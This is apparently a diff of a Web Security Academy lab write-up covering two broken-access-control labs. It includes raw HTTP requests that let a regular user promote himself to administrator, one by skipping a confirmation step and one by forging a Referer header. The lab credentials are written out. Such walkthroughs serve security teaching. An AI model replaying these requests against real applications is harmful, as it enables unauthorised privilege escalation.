+![wiener promoted to administrator](images/12-multi-step-no-access-control/09-completed.png)
 
-![In the screenshot: My Account — administrator logged in](images/12-multi-step-no-access-control/02-my-account-administrator.png)
+Only the intermediate step checked authorization. Jumping straight to the final step skipped every check.
 
-![In the screenshot: Admin panel — Users list (carlos, Upgrade user)](images/12-multi-step-no-access-control/03-admin-panel-users.png)
+Login as `administrator:admin`, open the admin panel, and click "Upgrade user" on `carlos`. The app shows a confirmation step ("Are you sure? Yes"). Inspecting Burp history reveals the final request: `POST /admin-roles` with body `action=upgrade&confirmed=true&username=carlos`.
 
-![In the screenshot: Admin panel — "Are you sure?" confirmation step](images/12-multi-step-no-access-control/04-confirm-upgrade.png)
+Log out, log in as `wiener:peter`, and send the final step directly, skipping the confirmation step:
 
-![In the screenshot: Burp HTTP history — POST /admin-roles (action=upgrade&confirmed=true&username=carlos)](images/12-multi-step-no-access-control/05-burp-admin-roles-request.png)
+```
+POST /admin-roles HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>
+Content-Type: application/x-www-form-urlencoded
 
-![In the screenshot: Login page — login as wiener](images/12-multi-step-no-access-control/06-login-wiener.png)
+action=upgrade&confirmed=true&username=wiener
+```
 
-![In the screenshot: My Account — wiener logged in](images/12-multi-step-no-access-control/07-my-account-wiener.png)
-
-![In the screenshot: Repeater — replay POST /admin-roles with username=wiener](images/12-multi-step-no-access-control/08-repeater-upgrade-wiener.png)
-
-![In the screenshot: wiener promoted to administrator](images/12-multi-step-no-access-control/09-completed.png)
+The server processes the upgrade without checking that `wiener`'s session authorized it. `wiener` is now an administrator.
 
 </details>
 
@@ -456,38 +432,31 @@ X-Original-Url= /admin/delete
 <details>
 <summary>13. Referer-based access control</summary>
 
-**What I did:**
-
-1. Login as `administrator:admin` to explore the admin panel
-2. Open My Account to confirm the administrator session
-3. Open Admin panel. See the user list with the `Upgrade user` button
-4. In Burp HTTP history, inspect the upgrade request: `GET /admin-roles?username=carlos&action=upgrade`. Access is enforced by the `Referer` header
-5. Log out, then log in as `wiener:peter`
-6. Open My Account to confirm the wiener session
-7. Observe the `Referer` header is user-controlled (attacker can set it)
-8. Replay the request with a forged `Referer: .../admin`: `GET /admin-roles?username=wiener&action=upgrade`. The flawed access control only checks the Referer
-9. Refresh. Wiener is now an administrator.
-
-**Why it worked:** the `Referer` header is fully client-controlled. Using it as an authorization signal lets any client forge the “expected” context.
-
 **Screenshots:**
 
-![In the screenshot: Login page — login as administrator](images/13-referer-based-access-control/01-login-administrator.png)
+![Login page login as administrator](images/13-referer-based-access-control/01-login-administrator.png)
+![My Account administrator logged in](images/13-referer-based-access-control/02-my-account-administrator.png)
+![Admin panel Users list carlos](images/13-referer-based-access-control/03-admin-panel-users.png)
+![Burp HTTP history GET /admin-roles?username=carlos&action=upgrade Referer-based](images/13-referer-based-access-control/04-burp-referer-request.png)
+![Login page login as wiener](images/13-referer-based-access-control/05-login-wiener.png)
+![My Account wiener logged in](images/13-referer-based-access-control/06-my-account-wiener.png)
+![Burp HTTP history my-account?id=wiener with Referer header](images/13-referer-based-access-control/07-burp-wiener-referer.png)
+![Repeater GET /admin-roles?username=wiener&action=upgrade with Referer /admin](images/13-referer-based-access-control/08-repeater-upgrade-wiener.png)
+![wiener promoted to administrator](images/13-referer-based-access-control/09-completed.png)
 
-![In the screenshot: My Account — administrator logged in](images/13-referer-based-access-control/02-my-account-administrator.png)
+The `Referer` header is fully client-controlled. Using it as an authorization signal lets any client forge the "expected" context.
 
-![In the screenshot: Admin panel — Users list (carlos)](images/13-referer-based-access-control/03-admin-panel-users.png)
+Login as `administrator:admin`, inspect the upgrade request: `GET /admin-roles?username=carlos&action=upgrade`. Access is enforced by checking the `Referer` header.
 
-![In the screenshot: Burp HTTP history — GET /admin-roles?username=carlos&action=upgrade (Referer-based)](images/13-referer-based-access-control/04-burp-referer-request.png)
+Log out, log in as `wiener:peter`, and replay the request with a forged `Referer`:
 
-![In the screenshot: Login page — login as wiener](images/13-referer-based-access-control/05-login-wiener.png)
+```
+GET /admin-roles?username=wiener&action=upgrade HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>
+Referer: https://<lab-id>.web-security-academy.net/admin
+```
 
-![In the screenshot: My Account — wiener logged in](images/13-referer-based-access-control/06-my-account-wiener.png)
-
-![In the screenshot: Burp HTTP history — my-account?id=wiener with Referer header](images/13-referer-based-access-control/07-burp-wiener-referer.png)
-
-![In the screenshot: Repeater — GET /admin-roles?username=wiener&action=upgrade with Referer /admin](images/13-referer-based-access-control/08-repeater-upgrade-wiener.png)
-
-![In the screenshot: wiener promoted to administrator](images/13-referer-based-access-control/09-completed.png)
+The flawed access control only checks the `Referer`, sees `/admin`, and grants the upgrade. `wiener` is now an administrator.
 
 </details>
